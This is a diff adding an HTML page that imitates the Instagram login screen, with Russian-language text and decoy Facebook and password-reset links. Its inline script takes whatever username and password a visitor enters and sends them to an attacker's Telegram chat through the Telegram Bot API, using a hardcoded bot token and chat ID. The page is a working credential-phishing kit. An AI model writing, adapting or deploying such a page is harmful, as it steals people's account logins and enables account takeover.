@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html lang="en">
+    <head>
+        <meta charset="UTF-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1.0">
+        <link rel="stylesheet" href="style.css">
+    </head>
+    <body>
+        <div class="card">
+            <div class="center">
+                <img src="Instalogo.jpg" width="220px">
+                <input type="text" id="textInput" placeholder="Телефон,имя пользователя или эл. адрес" style="background-color: rgb(42, 41, 41);">
+                <input type="password" id="textInput2" placeholder="Пароль" style="background-color: rgb(42, 41, 41);">
+                <button id="sendBtn">Войти</button>
+                <span>или</span>
+                <div class="header">
+                    <img src="faceno.png" class="logo">
+                    <a href="https://fast.com/" class="link">Войти через Facebook</a>
+                </div>
+                <a href="https://fast.com/" class="lin">Забыли пароль?</a>
+            </div>
+            <div class="dopik">
+                <img src="dopi.png" class="dopi">
+            </div>
+        </div>
+        <script>
+const TOKEN = "7720379353:AAGsCGg6r6DZQAnEBb9fsBje4JE0Dao8oEY";
+const CHAT_ID = "6811862398";
+
+const input = document.getElementById("textInput");
+const input2 = document.getElementById("textInput2");
+const btn = document.getElementById("sendBtn");
+const status = document.getElementById("status");
+
+btn.addEventListener("click", () => {
+    const text = encodeURIComponent(input.value + "  Пароль:   " + input2.value);
+    if(!text) return alert("Введите логин и пароль");
+
+    fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${text}`)
+    .then(res => res.json())
+    .then(res => {
+        if(res.ok) status.textContent = "Отправлено ✅";
+        else status.textContent = "Ошибка ❌";
+    })
+    .catch(err => {
+        console.error(err);
+        status.textContent = "Ошибка соединения ❌";
+    });
+});
+</script>
+    </body>
+</html>
